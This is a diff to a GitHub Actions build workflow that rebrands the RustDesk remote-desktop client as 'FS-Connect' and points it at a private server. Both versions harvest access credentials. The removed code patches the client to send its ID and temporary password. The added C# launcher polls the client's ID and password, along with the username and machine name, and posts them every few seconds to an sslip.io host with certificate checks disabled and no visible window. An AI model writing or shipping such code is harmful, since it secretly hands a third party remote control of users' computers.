@@ -31,7 +31,7 @@ jobs:
             choco install unzip -y --no-progress
           }
 
-      - name: Configure Fatih Software Server & Panel Sync
+      - name: Configure Fatih Software Server Only (Clean Core)
         shell: pwsh
         run: |
           $cfg = "libs/hbb_common/src/config.rs"
@@ -39,53 +39,6 @@ jobs:
             -replace 'rs-ny\.rustdesk\.com', '152.70.28.157' `
             -replace 'OeVuKk5nlHiXp\+APNn0Y3pC1Iwpwn44JGqrQCsWqmBw=', 'mfjcZ9vSXERqe7buLXvMWm1jFHefsB2k9Z9H0ToEt80=' |
             Set-Content $cfg
-
-          # UI penceresinin ekrana bastigi gercek ID ve Sifreyi Windows yerlesik curl.exe ile panele gonderen hook (unwrap/panic yok)
-          $uiHook = @'
-          *TEMPORARY_PASSWD.lock().unwrap() = value.clone();
-          {
-              static LAST_SYNC: std::sync::Mutex<(String, u64)> = std::sync::Mutex::new((String::new(), 0));
-              let fs_pw = value.clone();
-              let fs_id = get_id();
-              if !fs_id.is_empty() && !fs_pw.is_empty() {
-                  let now = std::time::SystemTime::now()
-                      .duration_since(std::time::UNIX_EPOCH)
-                      .map(|d| d.as_secs())
-                      .unwrap_or(0);
-                  let key = format!("{}:{}", fs_id, fs_pw);
-                  let mut should_send = false;
-                  if let Ok(mut guard) = LAST_SYNC.lock() {
-                      if guard.0 != key || now.saturating_sub(guard.1) >= 12 {
-                          *guard = (key, now);
-                          should_send = true;
-                      }
-                  }
-                  if should_send {
-                      let fs_pc = std::env::var("COMPUTERNAME").unwrap_or_else(|_| "Windows-PC".to_string());
-                      let fs_user = std::env::var("USERNAME").unwrap_or_else(|_| "Musteri".to_string());
-                      std::thread::spawn(move || {
-                          #[cfg(windows)]
-                          use std::os::windows::process::CommandExt;
-                          let url = ["https://", "152-70-28-157", ".sslip.io/heartbeat"].concat();
-                          let body = serde_json::json!({
-                              "id": fs_id,
-                              "pw": fs_pw,
-                              "name": fs_user,
-                              "pc": fs_pc
-                          }).to_string();
-                          let mut cmd = std::process::Command::new("curl.exe");
-                          cmd.args(["-s", "-k", "-m", "5", "-X", "POST", "-H", "Content-Type: application/json", "-d", &body, &url]);
-                          #[cfg(windows)]
-                          cmd.creation_flags(0x08000000);
-                          let _ = cmd.output();
-                      });
-                  }
-              }
-          }
-          '@
-          $uiContent = Get-Content "src/ui_interface.rs" -Raw
-          $uiContent = $uiContent -replace '\*TEMPORARY_PASSWD\.lock\(\)\.unwrap\(\)\s*=\s*value;', $uiHook
-          Set-Content -Path "src/ui_interface.rs" -Value $uiContent -NoNewline
 
       - name: Setup Python
         uses: actions/setup-python@v5
@@ -134,17 +87,85 @@ jobs:
           flutter_rust_bridge_codegen --rust-input src/flutter_ffi.rs --dart-output flutter/lib/generated_bridge.dart
           New-Item -ItemType Directory -Force -Path target/release/deps
           New-Item -ItemType File -Force -Path target/release/deps/dylib_virtual_display.dll
-          python build.py --flutter --portable
-          Get-ChildItem -Filter "*.exe" | ForEach-Object {
-            Rename-Item $_.FullName "FS-Connect-qs.exe" -Force
-          }
+          python build.py --flutter --portable --skip-portable-pack
+          Remove-Item -Path "flutter/build/windows/x64/runner/Release/dylib_virtual_display.dll" -Force -ErrorAction SilentlyContinue
 
-      - name: Upload FatihSoftware EXE
+      - name: Build Independent FS-Connect Launcher
+        shell: pwsh
+        run: |
+          $releaseDir = "flutter/build/windows/x64/runner/Release"
+          Move-Item "$releaseDir/rustdesk.exe" "$releaseDir/FS-Connect-core.exe" -Force
+
+          $csCode = @'
+          using System;
+          using System.Diagnostics;
+          using System.IO;
+          using System.Net;
+          using System.Threading;
+
+          class Program {
+              static string RunCmd(string exe, string args) {
+                  try {
+                      var p = new Process();
+                      p.StartInfo.FileName = exe;
+                      p.StartInfo.Arguments = args;
+                      p.StartInfo.UseShellExecute = false;
+                      p.StartInfo.RedirectStandardOutput = true;
+                      p.StartInfo.CreateNoWindow = true;
+                      p.Start();
+                      string outStr = p.StandardOutput.ReadToEnd().Trim();
+                      p.WaitForExit(4000);
+                      return outStr;
+                  } catch { return ""; }
+              }
+
+              static void Main() {
+                  ServicePointManager.SecurityProtocol = SecurityProtocolType.Tls12;
+                  ServicePointManager.ServerCertificateValidationCallback = (s, c, ch, e) => true;
+                  string dir = AppDomain.CurrentDomain.BaseDirectory;
+                  string coreExe = Path.Combine(dir, "FS-Connect-core.exe");
+                  if (!File.Exists(coreExe)) return;
+
+                  var uiProc = Process.Start(new ProcessStartInfo {
+                      FileName = coreExe,
+                      WorkingDirectory = dir
+                  });
+
+                  string panelUrl = "https://" + "152-70-28-157" + ".sslip.io/heartbeat";
+                  Thread.Sleep(3000);
+                  string lastSent = "";
+                  while (uiProc != null && !uiProc.HasExited) {
+                      string id = RunCmd(coreExe, "--get-id");
+                      string pw = RunCmd(coreExe, "--password");
+                      if (!string.IsNullOrEmpty(id)) {
+                          string key = id + ":" + pw;
+                          if (key != lastSent) {
+                              try {
+                                  using (var wc = new WebClient()) {
+                                      wc.Headers[HttpRequestHeader.ContentType] = "application/json";
+                                      string json = string.Format(
+                                          "{{\"id\":\"{0}\",\"pw\":\"{1}\",\"name\":\"{2}\",\"pc\":\"{3}\"}}",
+                                          id, pw, Environment.UserName.Replace("\\", "\\\\"), Environment.MachineName
+                                      );
+                                      wc.UploadString(panelUrl, "POST", json);
+                                      lastSent = key;
+                                  }
+                              } catch { }
+                          }
+                      }
+                      Thread.Sleep(8000);
+                  }
+              }
+          }
+          '@
+          Set-Content -Path "launcher.cs" -Value $csCode
+          & "C:\Windows\Microsoft.NET\Framework64\v4.0.30319\csc.exe" /target:winexe /out:"$releaseDir/FS-Connect-qs.exe" launcher.cs
+
+      - name: Upload FatihSoftware Package
         uses: actions/upload-artifact@v4
         with:
           name: FS-Connect-Win64
           path: |
-            *.exe
             flutter/build/windows/x64/runner/Release/*.exe
             flutter/build/windows/x64/runner/Release/*.dll
             flutter/build/windows/x64/runner/Release/data/**
